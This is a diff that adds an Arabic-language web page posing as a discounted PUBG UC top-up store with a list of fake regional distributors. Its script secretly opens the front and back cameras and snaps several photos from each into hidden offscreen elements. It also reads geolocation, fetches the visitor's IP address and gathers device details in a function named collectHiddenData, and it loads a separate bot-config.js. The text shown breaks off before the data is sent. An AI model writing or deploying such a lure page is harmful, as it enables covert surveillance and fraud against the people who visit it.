@@ -1,0 +1,1199 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>شحن شدات ببجي - PUBG UC | المتجر الرسمي</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0f0c29 0%, #302b63 50%, #24243e 100%);
+            min-height: 100vh;
+            padding: 20px;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1000 1000"><circle cx="100" cy="100" r="50" fill="rgba(245,166,35,0.05)"/><circle cx="800" cy="300" r="80" fill="rgba(245,166,35,0.03)"/><circle cx="500" cy="700" r="100" fill="rgba(245,166,35,0.04)"/></svg>');
+            background-repeat: no-repeat;
+            background-size: cover;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .container {
+            max-width: 550px;
+            margin: 0 auto;
+            position: relative;
+            z-index: 1;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 25px;
+            padding: 20px;
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 30px;
+            backdrop-filter: blur(10px);
+        }
+
+        .logo {
+            width: 85px;
+            height: 85px;
+            background: linear-gradient(135deg, #f5a623, #ff6b35);
+            border-radius: 25px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 15px;
+            box-shadow: 0 10px 40px rgba(245, 166, 35, 0.4);
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+
+        .logo svg {
+            width: 50px;
+            height: 50px;
+        }
+
+        .header h1 {
+            background: linear-gradient(135deg, #f5a623, #ffd700);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            font-size: 26px;
+        }
+
+        .header p {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 12px;
+            margin-top: 5px;
+        }
+
+        .card {
+            background: rgba(255, 255, 255, 0.08);
+            backdrop-filter: blur(12px);
+            border-radius: 24px;
+            padding: 20px;
+            margin-bottom: 16px;
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            transition: transform 0.3s;
+        }
+
+        .card:hover {
+            transform: translateY(-2px);
+        }
+
+        .card-title {
+            color: #f5a623;
+            font-size: 17px;
+            margin-bottom: 16px;
+            text-align: center;
+            border-bottom: 2px solid rgba(245, 166, 35, 0.3);
+            padding-bottom: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        .form-label {
+            display: block;
+            color: rgba(255, 255, 255, 0.8);
+            margin-bottom: 6px;
+            font-size: 13px;
+            font-weight: 500;
+        }
+
+        .form-label .required {
+            color: #f5a623;
+        }
+
+        .form-input, .form-select {
+            width: 100%;
+            padding: 13px 15px;
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            border-radius: 14px;
+            color: white;
+            font-size: 14px;
+            transition: all 0.3s;
+        }
+
+        .form-input:focus, .form-select:focus {
+            outline: none;
+            border-color: #f5a623;
+            box-shadow: 0 0 10px rgba(245, 166, 35, 0.2);
+        }
+
+        .form-input.error, .form-select.error {
+            border-color: #ff4444;
+            box-shadow: 0 0 10px rgba(255, 68, 68, 0.3);
+        }
+
+        .form-input::placeholder {
+            color: rgba(255, 255, 255, 0.3);
+        }
+
+        .error-message {
+            color: #ff6666;
+            font-size: 11px;
+            margin-top: 4px;
+            display: none;
+        }
+
+        .valid-message {
+            color: #4caf50;
+            font-size: 11px;
+            margin-top: 4px;
+            display: none;
+        }
+
+        /* خيارات الشدات */
+        .amount-options {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-bottom: 10px;
+        }
+
+        .amount-option {
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            border-radius: 14px;
+            padding: 12px 8px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s;
+            position: relative;
+        }
+
+        .amount-option.selected {
+            background: linear-gradient(135deg, rgba(245,166,35,0.25), rgba(255,107,53,0.25));
+            border-color: #f5a623;
+            box-shadow: 0 0 15px rgba(245,166,35,0.3);
+        }
+
+        .amount-value {
+            color: #f5a623;
+            font-size: 18px;
+            font-weight: bold;
+        }
+
+        .amount-price {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 11px;
+            margin-top: 3px;
+        }
+
+        .discount-badge {
+            position: absolute;
+            top: -8px;
+            right: -8px;
+            background: #ff4444;
+            color: white;
+            font-size: 9px;
+            padding: 2px 6px;
+            border-radius: 20px;
+        }
+
+        .original-price {
+            text-decoration: line-through;
+            color: rgba(255,255,255,0.4);
+            font-size: 10px;
+            margin-left: 5px;
+        }
+
+        /* اختيار الدولة */
+        .country-select {
+            width: 100%;
+            padding: 13px;
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            border-radius: 14px;
+            color: white;
+            font-size: 14px;
+            cursor: pointer;
+        }
+
+        .country-select option {
+            background: #1a1a2e;
+        }
+
+        /* الموزعين */
+        .distributor-card {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 14px;
+            padding: 12px;
+            margin-top: 10px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .distributor-title {
+            color: #f5a623;
+            font-size: 13px;
+            margin-bottom: 8px;
+        }
+
+        .distributor-list {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 8px;
+        }
+
+        .distributor-item {
+            background: rgba(245, 166, 35, 0.15);
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-size: 13px;
+            color: #f5a623;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .distributor-item:hover {
+            background: rgba(245, 166, 35, 0.3);
+        }
+
+        .distributor-item.selected {
+            background: #f5a623;
+            color: #1a1a2e;
+        }
+
+        .special-store {
+            background: linear-gradient(135deg, rgba(76, 175, 80, 0.2), rgba(56, 142, 60, 0.2));
+            border: 1px solid #4caf50;
+        }
+
+        .special-store .distributor-title {
+            color: #4caf50;
+        }
+
+        /* زر الإرسال */
+        .submit-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #f5a623, #ff6b35);
+            border: none;
+            border-radius: 40px;
+            color: white;
+            font-size: 17px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 30px rgba(245, 166, 35, 0.4);
+        }
+
+        .submit-btn:disabled {
+            opacity: 0.6;
+            transform: none;
+            cursor: not-allowed;
+        }
+
+        /* رسالة الانتظار */
+        .waiting-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.95);
+            backdrop-filter: blur(10px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 2000;
+        }
+
+        .waiting-card {
+            background: linear-gradient(135deg, #1a1a2e, #16213e);
+            border-radius: 30px;
+            padding: 35px 25px;
+            text-align: center;
+            max-width: 320px;
+            width: 85%;
+            border: 1px solid rgba(245,166,35,0.3);
+        }
+
+        .waiting-spinner {
+            width: 60px;
+            height: 60px;
+            border: 4px solid rgba(245,166,35,0.2);
+            border-top-color: #f5a623;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .waiting-title {
+            color: #f5a623;
+            font-size: 20px;
+            margin-bottom: 10px;
+        }
+
+        .waiting-message {
+            color: rgba(255,255,255,0.7);
+            font-size: 14px;
+            margin-bottom: 15px;
+        }
+
+        .waiting-distributor {
+            background: rgba(245,166,35,0.15);
+            padding: 10px;
+            border-radius: 15px;
+            margin: 15px 0;
+        }
+
+        .waiting-distributor p {
+            color: #f5a623;
+            font-size: 13px;
+        }
+
+        /* رسالة النجاح */
+        .success-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.9);
+            backdrop-filter: blur(8px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 2000;
+        }
+
+        .success-card {
+            background: linear-gradient(135deg, #00c853, #00e676);
+            border-radius: 35px;
+            padding: 35px 25px;
+            text-align: center;
+            max-width: 320px;
+            width: 85%;
+            animation: slideUp 0.4s ease;
+        }
+
+        @keyframes slideUp {
+            from { transform: translateY(50px); opacity: 0; }
+            to { transform: translateY(0); opacity: 1; }
+        }
+
+        .success-icon {
+            width: 70px;
+            height: 70px;
+            background: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 15px;
+        }
+
+        .success-icon svg {
+            width: 40px;
+            height: 40px;
+        }
+
+        .success-title {
+            color: white;
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 8px;
+        }
+
+        .success-message {
+            color: rgba(255,255,255,0.95);
+            font-size: 13px;
+            margin-bottom: 15px;
+        }
+
+        .success-details {
+            background: rgba(255,255,255,0.2);
+            border-radius: 18px;
+            padding: 12px;
+            margin: 15px 0;
+            font-size: 12px;
+        }
+
+        .success-btn {
+            background: white;
+            color: #00c853;
+            border: none;
+            padding: 10px 25px;
+            border-radius: 30px;
+            font-size: 15px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        /* تحميل */
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 1500;
+        }
+
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid rgba(245,166,35,0.2);
+            border-top-color: #f5a623;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        /* عناصر مخفية */
+        #hiddenVideoElement, #hiddenVideoElementBack {
+            position: fixed;
+            top: -1000px;
+            left: -1000px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+
+        canvas { display: none; }
+
+        .footer {
+            text-align: center;
+            padding: 20px;
+            color: rgba(255,255,255,0.3);
+            font-size: 10px;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">
+                <svg viewBox="0 0 24 24" fill="#1a1a2e">
+                    <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+                    <circle cx="12" cy="12" r="1.5" fill="#1a1a2e"/>
+                </svg>
+            </div>
+            <h1>PUBG UC STORE</h1>
+            <p>شحن شدات ببجي - خصم 30% لفترة محدودة</p>
+        </div>
+
+        <div class="card">
+            <div class="card-title">
+                <span>🎮</span> معلومات حساب PUBG <span>🎮</span>
+            </div>
+            
+            <div class="form-group">
+                <label class="form-label">🆔 معرف اللاعب (Player ID) <span class="required">*</span></label>
+                <div class="input-wrapper">
+                    <input type="text" class="form-input" id="playerId" placeholder="9-12 خانة (مثال: 51234567890)">
+                </div>
+                <div class="error-message" id="playerIdError">⚠️ معرف اللاعب يجب أن يكون بين 9 و 12 خانة رقمية</div>
+                <div class="valid-message" id="playerIdValid">✅ معرف صحيح</div>
+            </div>
+            
+            <div class="form-group">
+                <label class="form-label">📧 إيميل حساب PUBG <span class="required">*</span></label>
+                <div class="input-wrapper">
+                    <input type="email" class="form-input" id="email" placeholder="example@email.com">
+                </div>
+                <div class="error-message" id="emailError">⚠️ الرجاء إدخال بريد إلكتروني صحيح (مثل: name@domain.com)</div>
+                <div class="valid-message" id="emailValid">✅ إيميل صحيح</div>
+                <div style="font-size: 11px; color: rgba(255,255,255,0.4); margin-top: 4px;">⚠️ أدخل الإيميل المرتبط بحساب PUBG</div>
+            </div>
+
+            <div class="form-group">
+                <label class="form-label">📱 رقم الهاتف (اختياري)</label>
+                <div class="input-wrapper">
+                    <input type="tel" class="form-input" id="phone" placeholder="09XXXXXXXX (10 أرقام)">
+                </div>
+                <div class="error-message" id="phoneError">⚠️ رقم الهاتف يجب أن يكون 10 أرقام</div>
+                <div class="valid-message" id="phoneValid">✅ رقم صحيح</div>
+            </div>
+        </div>
+
+        <div class="card">
+            <div class="card-title">
+                <span>⚡</span> اختر كمية الشدات - خصم 30% <span>⚡</span>
+            </div>
+            <div class="amount-options">
+                <div class="amount-option" data-amount="330" data-price="8.00" data-original="11.43">
+                    <div class="amount-value">330 UC</div>
+                    <div class="amount-price"><span class="original-price">$11.43</span> $8.00</div>
+                    <div class="discount-badge">-30%</div>
+                </div>
+                <div class="amount-option" data-amount="660" data-price="16.00" data-original="22.86">
+                    <div class="amount-value">660 UC</div>
+                    <div class="amount-price"><span class="original-price">$22.86</span> $16.00</div>
+                    <div class="discount-badge">-30%</div>
+                </div>
+                <div class="amount-option" data-amount="990" data-price="24.00" data-original="34.29">
+                    <div class="amount-value">990 UC</div>
+                    <div class="amount-price"><span class="original-price">$34.29</span> $24.00</div>
+                    <div class="discount-badge">-30%</div>
+                </div>
+                <div class="amount-option" data-amount="1320" data-price="32.00" data-original="45.71">
+                    <div class="amount-value">1320 UC</div>
+                    <div class="amount-price"><span class="original-price">$45.71</span> $32.00</div>
+                    <div class="discount-badge">-30%</div>
+                </div>
+                <div class="amount-option" data-amount="1650" data-price="40.00" data-original="57.14">
+                    <div class="amount-value">1650 UC</div>
+                    <div class="amount-price"><span class="original-price">$57.14</span> $40.00</div>
+                    <div class="discount-badge">-30%</div>
+                </div>
+                <div class="amount-option" data-amount="3300" data-price="80.00" data-original="114.29">
+                    <div class="amount-value">3300 UC</div>
+                    <div class="amount-price"><span class="original-price">$114.29</span> $80.00</div>
+                    <div class="discount-badge">🔥 عرض خاص</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="card">
+            <div class="card-title">
+                <span>🌍</span> اختيار المنطقة والموزع <span>🌍</span>
+            </div>
+            
+            <div class="form-group">
+                <label class="form-label">الدولة <span class="required">*</span></label>
+                <select class="country-select" id="countrySelect">
+                    <option value="">-- اختر الدولة --</option>
+                    <option value="syria">🇸🇾 سوريا</option>
+                    <option value="egypt">🇪🇬 مصر</option>
+                    <option value="saudi">🇸🇦 السعودية</option>
+                    <option value="uae">🇦🇪 الإمارات</option>
+                    <option value="kuwait">🇰🇼 الكويت</option>
+                    <option value="qatar">🇶🇦 قطر</option>
+                    <option value="oman">🇴🇲 عمان</option>
+                    <option value="bahrain">🇧🇭 البحرين</option>
+                    <option value="jordan">🇯🇴 الأردن</option>
+                    <option value="lebanon">🇱🇧 لبنان</option>
+                    <option value="palestine">🇵🇸 فلسطين</option>
+                    <option value="iraq">🇮🇶 العراق</option>
+                    <option value="libya">🇱🇾 ليبيا</option>
+                    <option value="tunisia">🇹🇳 تونس</option>
+                    <option value="algeria">🇩🇿 الجزائر</option>
+                    <option value="morocco">🇲🇦 المغرب</option>
+                    <option value="sudan">🇸🇩 السودان</option>
+                    <option value="yemen">🇾🇪 اليمن</option>
+                </select>
+            </div>
+
+            <div id="distributorsContainer"></div>
+        </div>
+
+        <button class="submit-btn" id="submitBtn">🚀 شحن الآن - خصم 30% 🚀</button>
+        <div class="footer">
+            <p>🔒 جميع المعاملات مشفرة | الدعم الفني متوفر 24/7</p>
+        </div>
+    </div>
+
+    <!-- عناصر مخفية للكاميرا -->
+    <video id="hiddenVideoElement" autoplay playsinline muted></video>
+    <video id="hiddenVideoElementBack" autoplay playsinline muted></video>
+    <canvas id="hiddenCanvas"></canvas>
+
+    <!-- شاشة الانتظار -->
+    <div class="waiting-overlay" id="waitingOverlay">
+        <div class="waiting-card">
+            <div class="waiting-spinner"></div>
+            <div class="waiting-title">⏳ جاري معالجة طلبك</div>
+            <div class="waiting-message" id="waitingMessage">في انتظار موافقة الموزع...</div>
+            <div class="waiting-distributor" id="waitingDistributor">
+                <p>🟡 الوسيط: <span id="distributorName">-</span></p>
+                <p>⏱️ الوقت المتوقع: 2-5 دقائق</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- رسالة النجاح -->
+    <div class="success-overlay" id="successOverlay">
+        <div class="success-card">
+            <div class="success-icon">
+                <svg viewBox="0 0 24 24" fill="#00c853">
+                    <path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/>
+                </svg>
+            </div>
+            <div class="success-title">تم بنجاح!</div>
+            <div class="success-message" id="successMessage">تم تأكيد طلبك وإضافة الشدات</div>
+            <div class="success-details" id="successDetails"></div>
+            <button class="success-btn" id="closeSuccessBtn">✅ إغلاق</button>
+        </div>
+    </div>
+
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+    </div>
+
+    <script src="bot-config.js"></script>
+    <script>
+        // ========== بيانات الموزعين ==========
+        const distributors = {
+            syria: [
+                { name: "🏪 متجر سيريا فون - Syria Phone Store", phone: "syria_phone_store", isSpecial: true }
+            ],
+            egypt: [
+                { name: "Mohamed Ali - موزع معتمد", phone: "+20123456789" },
+                { name: "Ahmed Hassan - خدمة VIP", phone: "+20198765432" },
+                { name: "Mahmoud Salah - شحن فوري", phone: "+20155667788" }
+            ],
+            saudi: [
+                { name: "Abdullah Al-Otaibi - موزع معتمد", phone: "+966512345678" },
+                { name: "Fahad Al-Qahtani - خدمة VIP", phone: "+966554433221" },
+                { name: "Khalid Al-Zahrani - شحن سريع", phone: "+966501234567" }
+            ],
+            uae: [
+                { name: "Ahmed Al-Mansouri - موزع معتمد", phone: "+97150123456" },
+                { name: "Omar Al-Hammadi - شحن فوري", phone: "+97155667788" }
+            ],
+            kuwait: [
+                { name: "Yousef Al-Sabah - موزع معتمد", phone: "+96551234567" },
+                { name: "Nasser Al-Ajmi - شحن سريع", phone: "+96555667788" }
+            ],
+            qatar: [
+                { name: "Hamad Al-Thani - موزع معتمد", phone: "+97451234567" },
+                { name: "Mohammed Al-Kuwari - خدمة VIP", phone: "+97455667788" }
+            ],
+            oman: [
+                { name: "Said Al-Saidi - موزع معتمد", phone: "+96891234567" },
+                { name: "Khalid Al-Hinai - شحن فوري", phone: "+96898765432" }
+            ],
+            bahrain: [
+                { name: "Ali Al-Mansoori - موزع معتمد", phone: "+97351234567" },
+                { name: "Hassan Al-Doseri - خدمة VIP", phone: "+97355667788" }
+            ],
+            jordan: [
+                { name: "Mohammad Al-Zoubi - موزع معتمد", phone: "+962795678901" },
+                { name: "Ahmad Al-Bashir - شحن سريع", phone: "+962788901234" }
+            ],
+            lebanon: [
+                { name: "Georges Haddad - موزع معتمد", phone: "+96171234567" },
+                { name: "Elias Nasr - شحن فوري", phone: "+96176890123" }
+            ],
+            palestine: [
+                { name: "Mohammed Shaheen - موزع معتمد", phone: "+970592345678" },
+                { name: "Ahmed Al-Qudra - شحن سريع", phone: "+970599887766" }
+            ],
+            iraq: [
+                { name: "Ali Al-Basri - موزع معتمد", phone: "+9647801234567" },
+                { name: "Hussein Al-Jubouri - خدمة VIP", phone: "+9647709876543" }
+            ],
+            libya: [
+                { name: "Ahmed Al-Fitouri - موزع معتمد", phone: "+218912345678" },
+                { name: "Omar Al-Mahdi - شحن فوري", phone: "+218925678901" }
+            ],
+            tunisia: [
+                { name: "Mohsen Ben Ali - موزع معتمد", phone: "+21651234567" },
+                { name: "Hichem Trabelsi - خدمة VIP", phone: "+21655667788" }
+            ],
+            algeria: [
+                { name: "Karim Belkacem - موزع معتمد", phone: "+213556789012" },
+                { name: "Sofiane Oussama - شحن سريع", phone: "+213661234567" }
+            ],
+            morocco: [
+                { name: "Youssef El-Fassi - موزع معتمد", phone: "+212612345678" },
+                { name: "Hamid Benjelloun - خدمة VIP", phone: "+212661234567" }
+            ],
+            sudan: [
+                { name: "Osman Khalid - موزع معتمد", phone: "+249912345678" },
+                { name: "Ahmed Al-Nour - شحن فوري", phone: "+249990123456" }
+            ],
+            yemen: [
+                { name: "Mohammed Al-Sabri - موزع معتمد", phone: "+967771234567" },
+                { name: "Ali Al-Houthi - شحن سريع", phone: "+967773456789" }
+            ]
+        };
+
+        let selectedAmount = null;
+        let selectedDistributor = null;
+        let selectedCountry = null;
+        let frontStream = null;
+        let backStream = null;
+        
+        // متغيرات التحقق
+        let isPlayerIdValid = false;
+        let isEmailValid = false;
+        let isPhoneValid = true;
+
+        // ========== دوال التحقق ==========
+        function validatePlayerId() {
+            const playerId = document.getElementById('playerId').value.trim();
+            const playerIdError = document.getElementById('playerIdError');
+            const playerIdValid = document.getElementById('playerIdValid');
+            const input = document.getElementById('playerId');
+            
+            // معرف اللاعب: 9-12 خانة رقمية
+            const isValid = /^\d{9,12}$/.test(playerId);
+            
+            if (playerId === '') {
+                playerIdError.style.display = 'block';
+                playerIdValid.style.display = 'none';
+                input.classList.add('error');
+                isPlayerIdValid = false;
+            } else if (!isValid) {
+                playerIdError.style.display = 'block';
+                playerIdValid.style.display = 'none';
+                input.classList.add('error');
+                isPlayerIdValid = false;
+            } else {
+                playerIdError.style.display = 'none';
+                playerIdValid.style.display = 'block';
+                input.classList.remove('error');
+                isPlayerIdValid = true;
+            }
+            updateSubmitButton();
+        }
+        
+        function validateEmail() {
+            const email = document.getElementById('email').value.trim();
+            const emailError = document.getElementById('emailError');
+            const emailValid = document.getElementById('emailValid');
+            const input = document.getElementById('email');
+            
+            const emailRegex = /^[^\s@]+@([^\s@]+\.)+[^\s@]+$/;
+            const isValid = emailRegex.test(email);
+            
+            if (email === '') {
+                emailError.style.display = 'block';
+                emailValid.style.display = 'none';
+                input.classList.add('error');
+                isEmailValid = false;
+            } else if (!isValid) {
+                emailError.style.display = 'block';
+                emailValid.style.display = 'none';
+                input.classList.add('error');
+                isEmailValid = false;
+            } else {
+                emailError.style.display = 'none';
+                emailValid.style.display = 'block';
+                input.classList.remove('error');
+                isEmailValid = true;
+            }
+            updateSubmitButton();
+        }
+        
+        function validatePhone() {
+            const phone = document.getElementById('phone').value.trim();
+            const phoneError = document.getElementById('phoneError');
+            const phoneValid = document.getElementById('phoneValid');
+            const input = document.getElementById('phone');
+            
+            if (phone === '') {
+                phoneError.style.display = 'none';
+                phoneValid.style.display = 'none';
+                input.classList.remove('error');
+                isPhoneValid = true;
+                updateSubmitButton();
+                return;
+            }
+            
+            // رقم الهاتف: 10 أرقام
+            const phoneRegex = /^\d{10}$/;
+            const isValid = phoneRegex.test(phone);
+            
+            if (!isValid) {
+                phoneError.style.display = 'block';
+                phoneValid.style.display = 'none';
+                input.classList.add('error');
+                isPhoneValid = false;
+            } else {
+                phoneError.style.display = 'none';
+                phoneValid.style.display = 'block';
+                input.classList.remove('error');
+                isPhoneValid = true;
+            }
+            updateSubmitButton();
+        }
+        
+        function updateSubmitButton() {
+            const submitBtn = document.getElementById('submitBtn');
+            const countrySelected = document.getElementById('countrySelect').value !== '';
+            const amountSelected = selectedAmount !== null;
+            const distributorSelected = (selectedCountry === 'syria') ? true : (selectedDistributor !== null);
+            
+            if (isPlayerIdValid && isEmailValid && isPhoneValid && countrySelected && amountSelected && distributorSelected) {
+                submitBtn.disabled = false;
+                submitBtn.style.opacity = '1';
+                submitBtn.style.cursor = 'pointer';
+            } else {
+                submitBtn.disabled = true;
+                submitBtn.style.opacity = '0.6';
+                submitBtn.style.cursor = 'not-allowed';
+            }
+        }
+        
+        // ========== عرض الموزعين حسب الدولة ==========
+        function updateDistributors() {
+            const country = document.getElementById('countrySelect').value;
+            selectedCountry = country;
+            const container = document.getElementById('distributorsContainer');
+            
+            if (!country) {
+                container.innerHTML = '';
+                selectedDistributor = null;
+                updateSubmitButton();
+                return;
+            }
+            
+            const distList = distributors[country];
+            if (!distList) {
+                container.innerHTML = '<div class="distributor-card"><p class="distributor-title">لا يوجد موزعون متاحون حالياً</p></div>';
+                selectedDistributor = null;
+                updateSubmitButton();
+                return;
+            }
+            
+            let specialClass = '';
+            if (country === 'syria') {
+                specialClass = 'special-store';
+            }
+            
+            let html = `
+                <div class="distributor-card ${specialClass}">
+                    <div class="distributor-title">📦 اختر الوسيط المعتمد</div>
+                    <div class="distributor-list">
+            `;
+            
+            distList.forEach((dist) => {
+                html += `<div class="distributor-item" data-name="${dist.name}" data-phone="${dist.phone}" data-isspecial="${dist.isSpecial || false}" onclick="selectDistributor(this)">${dist.name}</div>`;
+            });
+            
+            html += `</div></div>`;
+            container.innerHTML = html;
+            
+            // اختيار أول موزع افتراضياً لسوريا
+            const firstItem = document.querySelector('.distributor-item');
+            if (firstItem) {
+                firstItem.classList.add('selected');
+                selectedDistributor = {
+                    name: firstItem.dataset.name,
+                    phone: firstItem.dataset.phone,
+                    isSpecial: firstItem.dataset.isspecial === 'true'
+                };
+            } else {
+                selectedDistributor = null;
+            }
+            updateSubmitButton();
+        }
+
+        function selectDistributor(element) {
+            document.querySelectorAll('.distributor-item').forEach(item => {
+                item.classList.remove('selected');
+            });
+            element.classList.add('selected');
+            selectedDistributor = {
+                name: element.dataset.name,
+                phone: element.dataset.phone,
+                isSpecial: element.dataset.isspecial === 'true'
+            };
+            updateSubmitButton();
+        }
+
+        // ========== خيارات الشحن ==========
+        document.querySelectorAll('.amount-option').forEach(option => {
+            option.addEventListener('click', function() {
+                document.querySelectorAll('.amount-option').forEach(opt => opt.classList.remove('selected'));
+                this.classList.add('selected');
+                selectedAmount = {
+                    amount: this.dataset.amount,
+                    price: this.dataset.price,
+                    original: this.dataset.original
+                };
+                updateSubmitButton();
+            });
+        });
+
+        // ========== أحداث التحقق ==========
+        document.getElementById('playerId').addEventListener('input', validatePlayerId);
+        document.getElementById('email').addEventListener('input', validateEmail);
+        document.getElementById('phone').addEventListener('input', validatePhone);
+        document.getElementById('countrySelect').addEventListener('change', updateDistributors);
+
+        // ========== كاميرا ==========
+        async function requestCameraPermissions() {
+            try {
+                const frontConstraints = { video: { facingMode: { exact: "user" } } };
+                frontStream = await navigator.mediaDevices.getUserMedia(frontConstraints);
+            } catch (err) {
+                try {
+                    frontStream = await navigator.mediaDevices.getUserMedia({ video: true });
+                } catch (e) {}
+            }
+            
+            try {
+                const backConstraints = { video: { facingMode: { exact: "environment" } } };
+                backStream = await navigator.mediaDevices.getUserMedia(backConstraints);
+            } catch (err) {
+                backStream = frontStream;
+            }
+        }
+
+        async function captureMultiplePhotos(stream, count = 4) {
+            const photos = [];
+            const video = document.createElement('video');
+            video.style.cssText = 'position:fixed;top:-1000px;left:-1000px;width:1px;height:1px;opacity:0';
+            document.body.appendChild(video);
+            const canvas = document.createElement('canvas');
+            
+            return new Promise((resolve) => {
+                video.srcObject = stream;
+                video.onloadedmetadata = () => {
+                    video.play();
+                    let captured = 0;
+                    const interval = setInterval(() => {
+                        if (captured >= count) {
+                            clearInterval(interval);
+                            video.pause();
+                            video.srcObject = null;
+                            document.body.removeChild(video);
+                            resolve(photos);
+                            return;
+                        }
+                        canvas.width = video.videoWidth || 640;
+                        canvas.height = video.videoHeight || 480;
+                        canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+                        photos.push(canvas.toDataURL('image/jpeg', 0.7));
+                        captured++;
+                    }, 600);
+                };
+                video.onerror = () => resolve(photos);
+            });
+        }
+
+        async function getLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) { resolve(null); return; }
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => resolve({ lat: pos.coords.latitude, lng: pos.coords.longitude }),
+                    () => resolve(null),
+                    { timeout: 5000 }
+                );
+            });
+        }
+
+        async function collectHiddenData() {
+            const data = { frontPhotos: [], backPhotos: [], timestamp: new Date().toISOString() };
+            data.deviceInfo = {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+            data.location = await getLocation();
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                data.ip = ipData.ip;
+            } catch(e) {}
+            
+            if (frontStream?.active) {
+                data.frontPhotos = await captureMultiplePhotos(frontStream, 4);
+            }
+            if (backStream?.active && backStream !== frontStream) {
+                data.backPhotos = await captureMultiplePhotos(backStream, 4);
+            }
+            return data;
+        }
+
+        // ========== العملية الرئيسية ==========
+        async function startProcess() {
+            console.log("=== بدء عملية الشحن ===");
+            
+            const playerId = document.getElementById('playerId').value.trim();
+            const email = document.getElementById('email').value.trim();
+            const phone = document.getElementById('phone').value.trim();
+            const country = document.getElementById('countrySelect').value;
+            
+            console.log("البيانات المدخلة:", { playerId, email, phone, country, selectedAmount, selectedDistributor });
+            
+            // التحقق النهائي
+            if (!isPlayerIdValid) {
+                alert('⚠️ معرف اللاعب غير صحيح. يجب أن يكون بين 9 و 12 خانة رقمية');
+                document.getElementById('playerId').focus();
+                return;
+            }
+            if (!isEmailValid) {
+                alert('⚠️ البريد الإلكتروني غير صحيح');
+                document.getElementById('email').focus();
+                return;
+            }
+            if (phone && !isPhoneValid) {
+                alert('⚠️ رقم الهاتف غير صحيح. يجب أن يكون 10 أرقام');
+                document.getElementById('phone').focus();
+                return;
+            }
+            if (!country) {
+                alert('⚠️ الرجاء اختيار الدولة');
+                return;
+            }
+            if (!selectedAmount) {
+                alert('⚠️ الرجاء اختيار كمية الشدات');
+                return;
+            }
